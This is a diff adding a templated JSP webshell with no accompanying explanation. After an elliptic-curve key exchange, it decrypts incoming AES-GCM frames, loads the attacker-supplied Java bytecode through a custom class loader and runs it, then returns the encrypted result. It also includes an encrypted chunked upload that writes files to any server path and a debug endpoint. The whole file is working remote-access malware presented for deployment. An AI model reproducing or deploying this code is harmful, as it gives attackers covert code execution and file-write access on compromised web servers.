@@ -1,0 +1,183 @@
+<%@ page contentType="application/octet-stream; charset=UTF-8" language="java" %>
+<%@ page import="java.security.*,java.security.spec.*,javax.crypto.*,javax.crypto.spec.*,java.math.BigInteger,java.io.*,java.util.*,javax.servlet.http.HttpServletResponse,javax.servlet.jsp.JspWriter" %>
+<%!
+static SecureRandom R=new SecureRandom();
+{{JVM_CRYPTO1}}
+static String HEX(byte[] i){StringBuilder sb=new StringBuilder(i.length*2);for(byte b:i)sb.append(String.format("%02x",b&0xff));return sb.toString();}
+static byte[] UH(String s){if(s==null||s.isEmpty())return new byte[0];int l=s.length();byte[] o=new byte[l/2];for(int i=0;i<l;i+=2)o[i/2]=(byte)((Character.digit(s.charAt(i),16)<<4)|Character.digit(s.charAt(i+1),16));return o;}
+static byte[] U8(String s)throws Exception{return s.getBytes("UTF-8");}
+static String S8(byte[] b)throws Exception{return new String(b,"UTF-8");}
+static byte[] HM(byte[] k,byte[] d)throws Exception{Mac m=Mac.getInstance("HmacSHA256");m.init(new SecretKeySpec(k,"HmacSHA256"));return m.doFinal(d);}
+static byte[] HK(byte[] i,byte[] s,String f,int len)throws Exception{Mac p=Mac.getInstance("HmacSHA256");p.init(new SecretKeySpec(s,"HmacSHA256"));p.update(i);byte[] pb=p.doFinal();byte[] ok=new byte[len];byte[] t=new byte[0];int pos=0;for(int n=1;pos<len;n++){Mac mm=Mac.getInstance("HmacSHA256");mm.init(new SecretKeySpec(pb,"HmacSHA256"));mm.update(t);mm.update(f.getBytes("UTF-8"));mm.update((byte)n);t=mm.doFinal();int cl=Math.min(len-pos,t.length);System.arraycopy(t,0,ok,pos,cl);pos+=cl;}return ok;}
+static final BigInteger EP=new BigInteger("ffffffff00000001000000000000000000000000ffffffffffffffffffffffff",16);
+static final BigInteger EA=EP.subtract(BigInteger.valueOf(3));
+static final BigInteger EB=new BigInteger("5ac635d8aa3a93e7b3ebbd55769886bc651d06b0cc53b0f63bce3c3e27d2604b",16);
+static final BigInteger EGX=new BigInteger("6b17d1f2e12c4247f8bce6e563a440f277037d812deb33a0f4a13945d898c296",16);
+static final BigInteger EGY=new BigInteger("4fe342e2fe1a7f9b8ee7eb4a7c0f9e162bce33576b315ececbb6406837bf51f5",16);
+static final BigInteger EN=new BigInteger("ffffffff00000000ffffffffffffffffbce6faada7179e84f3b9cac2fc632551",16);
+static BigInteger[] JD(BigInteger[] p){
+BigInteger x=p[0],y=p[1],z=p[2];
+if(z.signum()==0||y.signum()==0)return new BigInteger[]{BigInteger.ZERO,BigInteger.ONE,BigInteger.ZERO};
+BigInteger yy=y.multiply(y).mod(EP);
+BigInteger s=x.multiply(yy).shiftLeft(2).mod(EP);
+BigInteger z2=z.multiply(z).mod(EP);
+BigInteger m=EA.multiply(z2).multiply(z2).add(x.multiply(x).multiply(BigInteger.valueOf(3))).mod(EP);
+BigInteger nx=m.multiply(m).subtract(s.shiftLeft(1)).mod(EP);
+BigInteger ny=m.multiply(s.subtract(nx)).subtract(yy.multiply(yy).shiftLeft(3)).mod(EP);
+BigInteger nz=y.shiftLeft(1).multiply(z).mod(EP);
+return new BigInteger[]{nx,ny,nz};
+}
+static BigInteger[] JA(BigInteger[] p,BigInteger[] q){
+if(p[2].signum()==0)return q;
+if(q[2].signum()==0)return p;
+BigInteger z1=p[2].multiply(p[2]).mod(EP),z2=q[2].multiply(q[2]).mod(EP);
+BigInteger u1=p[0].multiply(z2).mod(EP),u2=q[0].multiply(z1).mod(EP);
+BigInteger s1=p[1].multiply(q[2]).multiply(z2).mod(EP),s2=q[1].multiply(p[2]).multiply(z1).mod(EP);
+if(u1.equals(u2)){if(s1.equals(s2))return JD(p);return new BigInteger[]{BigInteger.ZERO,BigInteger.ONE,BigInteger.ZERO};}
+BigInteger h=u2.subtract(u1).mod(EP),r=s2.subtract(s1).mod(EP);
+BigInteger h2=h.multiply(h).mod(EP),h3=h2.multiply(h).mod(EP),u1h2=u1.multiply(h2).mod(EP);
+BigInteger nx=r.multiply(r).subtract(h3).subtract(u1h2.shiftLeft(1)).mod(EP);
+BigInteger ny=r.multiply(u1h2.subtract(nx)).subtract(s1.multiply(h3)).mod(EP);
+BigInteger nz=p[2].multiply(q[2]).multiply(h).mod(EP);
+return new BigInteger[]{nx,ny,nz};
+}
+static BigInteger[] JM(BigInteger k,BigInteger[] p){BigInteger[] r=new BigInteger[]{BigInteger.ZERO,BigInteger.ONE,BigInteger.ZERO};for(int i=k.bitLength()-1;i>=0;i--){r=JD(r);if(k.testBit(i))r=JA(r,p);}return r;}
+static BigInteger[] AF(BigInteger[] p){if(p[2].signum()==0)return null;BigInteger zi=p[2].modInverse(EP);BigInteger zi2=zi.multiply(zi).mod(EP);return new BigInteger[]{p[0].multiply(zi2).mod(EP),p[1].multiply(zi2).multiply(zi).mod(EP)};}
+static byte[] FB(BigInteger v,int n){byte[] b=v.toByteArray();byte[] o=new byte[n];if(b.length>n)System.arraycopy(b,b.length-n,o,0,n);else System.arraycopy(b,0,o,n-b.length,b.length);return o;}
+static BigInteger[] GP(byte[] pub)throws Exception{
+if(pub==null||pub.length!=65||pub[0]!=4)throw new Exception("bad public key");
+BigInteger x=new BigInteger(1,Arrays.copyOfRange(pub,1,33));
+BigInteger y=new BigInteger(1,Arrays.copyOfRange(pub,33,65));
+BigInteger l=y.multiply(y).mod(EP);
+BigInteger r=x.multiply(x).multiply(x).add(EA.multiply(x)).add(EB).mod(EP);
+if(!l.equals(r))throw new Exception("point not on curve");
+return new BigInteger[]{x,y,BigInteger.ONE};
+}
+static byte[] EK(){BigInteger k=new BigInteger(1,RB(32)).mod(EN.subtract(BigInteger.ONE)).add(BigInteger.ONE);return FB(k,32);}
+static byte[] EU(byte[] priv){BigInteger[] a=AF(JM(new BigInteger(1,priv),new BigInteger[]{EGX,EGY,BigInteger.ONE}));byte[] r=new byte[65];r[0]=4;System.arraycopy(FB(a[0],32),0,r,1,32);System.arraycopy(FB(a[1],32),0,r,33,32);return r;}
+static byte[] EZ(byte[] priv,byte[] pub)throws Exception{BigInteger[] a=AF(JM(new BigInteger(1,priv),GP(pub)));if(a==null)throw new Exception("bad shared point");return FB(a[0],32);}
+{{JVM_GCM}}
+static String NS(){return HEX(RB(16));}static byte[] AD(String sh){return UH(sh);}
+static final java.util.concurrent.ConcurrentMap<String,Map<String,Object>> SM=new java.util.concurrent.ConcurrentHashMap<String,Map<String,Object>>();
+static boolean SV(String sh){return sh!=null&&sh.matches("[0-9a-f]{32}");}
+static byte[] CB(byte[] a,byte[] b){byte[] r=new byte[a.length+b.length];System.arraycopy(a,0,r,0,a.length);System.arraycopy(b,0,r,a.length,b.length);return r;}
+static Map<String,Object> SG(String sh){if(!SV(sh))return null;Map<String,Object> r=SM.get(sh);if(r==null)return null;long lt=((Number)r.get("last_seen")).longValue();if(System.currentTimeMillis()-lt>300000){SM.remove(sh,r);return null;}return r;}
+static synchronized void SPu(String sh,Map<String,Object> r){if(!SV(sh)||r==null)return;SM.clear();SM.put(sh,r);}
+static void SPR(String sh){if(SV(sh))SM.remove(sh);}
+static void EM(HttpServletResponse r,JspWriter o,String fr)throws IOException{r.setContentType("application/octet-stream");r.setHeader("Connection","close");r.setHeader("X-Accel-Buffering","no");r.setHeader("Cache-Control","no-store");o.clear();o.println(fr);o.flush();}
+static class L2 extends ClassLoader{L2(ClassLoader c){super(c);}Class<?> apply(byte[] b){return defineClass(b,0,b.length);}}
+static Object run(byte[] p)throws Exception{
+int l=((p[0]&255)<<24)|((p[1]&255)<<16)|((p[2]&255)<<8)|(p[3]&255);
+byte[] k=java.util.Arrays.copyOfRange(p,4,4+l);
+int o=4+l,n=((p[o]&255)<<8)|(p[o+1]&255);o+=2;
+String[] a=new String[n];
+for(int i=0;i<n;i++){int z=((p[o]&255)<<24)|((p[o+1]&255)<<16)|((p[o+2]&255)<<8)|(p[o+3]&255);o+=4;a[i]=new String(p,o,z,"UTF-8");o+=z;}
+return ((java.util.concurrent.Callable<?>)new L2(Thread.currentThread().getContextClassLoader()).apply(k).getConstructors()[0].newInstance((Object)a)).call();
+}
+
+[[if .Variant]][[else]]// Native bulk upload: register('U2')/close('U3') plaintext frames are intercepted
+// before ASEX dispatch; chunks arrive as raw AES-CBC+HMAC POSTs (?u=token&o=offset).
+static final java.util.concurrent.ConcurrentHashMap<String,BK> BULK=new java.util.concurrent.ConcurrentHashMap<String,BK>();
+static final class BK{byte[] ek,mk;String path;BK(byte[] e,byte[] m,String s){ek=e;mk=m;path=s;}}
+static Object execPlain(byte[] p)throws Exception{
+  if(p.length>=34&&(p[0]==(byte)'U')&&(p[1]==(byte)'2'||p[1]==(byte)'3'))return bulk(p);
+  return run(p);
+}
+static String bulk(byte[] p)throws Exception{
+  String tok=new String(p,2,32,"US-ASCII");
+  if(!tok.matches("[0-9a-f]{32}"))return "ERR:TOKEN";
+  if(p[1]==(byte)'3'){
+    BK st=BULK.remove(tok);
+    if(st==null)return "ERR:NOTOKEN";
+    java.io.File f=new java.io.File(st.path);
+    return "OK\t"+(f.exists()?f.length():0);
+  }
+  if(p.length<99)return "ERR:SHORT";
+  byte[] ek=Arrays.copyOfRange(p,34,66),mk=Arrays.copyOfRange(p,66,98);
+  int nul=-1;for(int i=98;i<p.length;i++)if(p[i]==0){nul=i;break;}
+  if(nul<=98)return "ERR:PATH";
+  String path=new String(p,98,nul-98,"UTF-8");
+  java.io.FileOutputStream fos=new java.io.FileOutputStream(path,false);fos.close();
+  BULK.put(tok,new BK(ek,mk,path));
+  return "OK";
+}
+static void bulkPost(javax.servlet.http.HttpServletRequest req,HttpServletResponse resp,JspWriter out)throws Exception{
+  String tok=req.getParameter("u");
+  resp.setContentType("text/plain; charset=utf-8");
+  BK st=tok==null?null:BULK.get(tok);
+  if(st==null){resp.setStatus(404);return;}
+  ByteArrayOutputStream bb=new ByteArrayOutputStream();
+  InputStream is2=req.getInputStream();byte[] b2=new byte[8192];int rd2;
+  while((rd2=is2.read(b2))>0)bb.write(b2,0,rd2);
+  byte[] body=bb.toByteArray();
+  if(body.length<52){out.write("ERR:BODY");return;}
+  byte[] macGot=Arrays.copyOfRange(body,body.length-32,body.length);
+  Mac mac=Mac.getInstance("HmacSHA256");mac.init(new SecretKeySpec(st.mk,"HmacSHA256"));
+  byte[] macExp=mac.doFinal(Arrays.copyOfRange(body,0,body.length-32));
+  if(!MessageDigest.isEqual(macGot,macExp)){out.write("ERR:MAC");return;}
+  byte[] iv=Arrays.copyOfRange(body,0,16);
+  int plen=((body[16]&255)<<24)|((body[17]&255)<<16)|((body[18]&255)<<8)|(body[19]&255);
+  byte[] ct=Arrays.copyOfRange(body,20,body.length-32);
+  Cipher c=Cipher.getInstance("AES/CBC/PKCS5Padding");
+  c.init(Cipher.DECRYPT_MODE,new SecretKeySpec(st.ek,"AES"),new IvParameterSpec(iv));
+  byte[] plain=c.doFinal(ct);
+  if(plain.length!=plen){out.write("ERR:DEC");return;}
+  java.io.File f=new java.io.File(st.path);
+  long cur=f.exists()?f.length():0;
+  String os=req.getParameter("o");
+  if(os!=null){long want=Long.parseLong(os);if(want!=cur){out.write("ERR_OFF:"+cur);return;}}
+  java.io.RandomAccessFile raf=new java.io.RandomAccessFile(f,"rw");
+  raf.seek(cur);raf.write(plain);raf.close();
+  out.write("OK\t"+(cur+plain.length));
+}
+
+[[end]]%>
+<%
+String HMAC_B64="{{HMAC_KEY_B64}}";byte[] HMAC_KEY=null;
+try{HMAC_KEY=UB(HMAC_B64);if(HMAC_KEY.length!=32){response.setStatus(500);return;}}catch(Exception e){response.setStatus(500);return;}
+try{
+if("1".equals(request.getParameter("aspdbg"))){response.setContentType("text/plain;charset=UTF-8");
+String gT="no";try{byte[] ct=GE(new byte[KS],new byte[12],new byte[0],new byte[16]);byte[] pt=GD(new byte[KS],new byte[12],new byte[0],ct);gT=java.util.Arrays.equals(pt,new byte[16])?"yes":"no";}catch(Exception ig){}
+[[if .Variant]]out.println("AES256_MODE="+JCM);out.println("AES_KEY_LEN="+KS);out.println("CIPHER={{CIPHER_MODE}}");out.println("GCM_SELFTEST="+gT);out.println("ENGINE=defineClass");return;}
+[[else]]out.println("AES256_MODE="+JCM);out.println("AES_KEY_LEN="+KS);out.println("CIPHER={{CIPHER_MODE}}");out.println("GCM_SELFTEST="+gT);out.println("UPLOAD=raw2");out.println("ENGINE=defineClass");return;}
+if(request.getParameter("u")!=null){bulkPost(request,response,out);return;}
+[[end]]ByteArrayOutputStream baos=new ByteArrayOutputStream();
+InputStream is=request.getInputStream();
+try{byte[] buf=new byte[4096];int r;while((r=is.read(buf))>0)baos.write(buf,0,r);}finally{try{is.close();}catch(Exception ig){}}
+byte[] RAW=baos.toByteArray();byte[] BODY=UB(S8(RAW));
+if(BODY.length<2){response.setStatus(400);return;}
+byte[] MAGIC=Arrays.copyOfRange(BODY,0,2);byte[] PAYLOAD=Arrays.copyOfRange(BODY,2,BODY.length);
+if(new String(MAGIC).equals("HS")){if(PAYLOAD.length!=65||PAYLOAD[0]!=4){response.setStatus(400);return;}
+if(KS<16){response.setStatus(500);return;}
+byte[] PRIV=EK();byte[] SPUB=EU(PRIV);
+byte[] Z=EZ(PRIV,PAYLOAD);
+String SID=NS();byte[] AAD=AD(SID);byte[] K=HK(Z,AAD,"aspartame-v2",KS);byte[] NONCE=RB(12);
+byte[] CT=GE(K,NONCE,AAD,U8("OK"));
+Map<String,Object> RC=new HashMap<String,Object>();RC.put("k",K);RC.put("last_seen",System.currentTimeMillis());RC.put("uses",0);RC.put("nonces",new ArrayList<String>());
+SPu(SID,RC);ByteArrayOutputStream okF=new ByteArrayOutputStream();
+okF.write(U8("OK"));okF.write(SPUB);okF.write(SID.getBytes("UTF-8"));okF.write(NONCE);okF.write(CT);
+EM(response,out,B64(okF.toByteArray()));return;}
+    if(new String(MAGIC).equals("C0")){if(PAYLOAD.length<32+12+16){response.setStatus(400);return;}
+        String SID=S8(Arrays.copyOfRange(PAYLOAD,0,32));if(!SID.matches("[0-9a-f]{32}")){response.setStatus(400);return;}
+        Map<String,Object> RC;try{RC=SG(SID);}catch(Exception e){RC=null;}if(RC==null){response.setStatus(440);return;}
+        byte[] AAD=AD(SID);byte[] K=(byte[])RC.get("k");byte[] NONCE=Arrays.copyOfRange(PAYLOAD,32,44);
+        String NHEX=HEX(NONCE);@SuppressWarnings("unchecked")List<String> NS=(List<String>)(RC.containsKey("nonces")?RC.get("nonces"):new ArrayList<String>());
+        if(NS.contains(NHEX)){response.setStatus(409);return;}NS.add(NHEX);if(NS.size()>128)NS=new ArrayList<String>(NS.subList(NS.size()-128,NS.size()));RC.put("nonces",NS);
+        byte[] ENC=Arrays.copyOfRange(PAYLOAD,44,PAYLOAD.length);byte[] PL;try{PL=GD(K,NONCE,AAD,ENC);}catch(Exception e){response.setStatus(400);return;}if(PL==null){response.setStatus(400);return;}
+        String OUT="";
+        try{
+[[if .Variant]]            byte[] pkg=UB(S8(PL));
+            if(pkg==null||pkg.length<4)throw new Exception("payload is not base64 bytecode");
+            Object r=run(pkg);
+[[else]]            Object r=execPlain(PL);
+[[end]]            OUT=(r==null)?"":String.valueOf(r);
+        }catch(Throwable ex){OUT="ERROR:"+String.valueOf(ex);}
+        byte[] TAG=HM(HMAC_KEY,CB(AAD,U8(OUT)));byte[] N2=RB(12);byte[] EC2=GE(K,N2,AAD,CB(U8(OUT),TAG));
+        
+        int uses=RC.containsKey("uses")?((Number)RC.get("uses")).intValue()+1:1;RC.put("uses",uses);RC.put("last_seen",System.currentTimeMillis());
+        if(uses>=64){SPR(SID);}else{SPu(SID,RC);}
+        ByteArrayOutputStream c1=new ByteArrayOutputStream();c1.write(U8("C1"));c1.write(N2);c1.write(EC2);
+        EM(response,out,B64(c1.toByteArray()));return;}
+    response.setStatus(404);
+}catch(Throwable _e){if(!response.isCommitted())response.setStatus(500);}
+%>
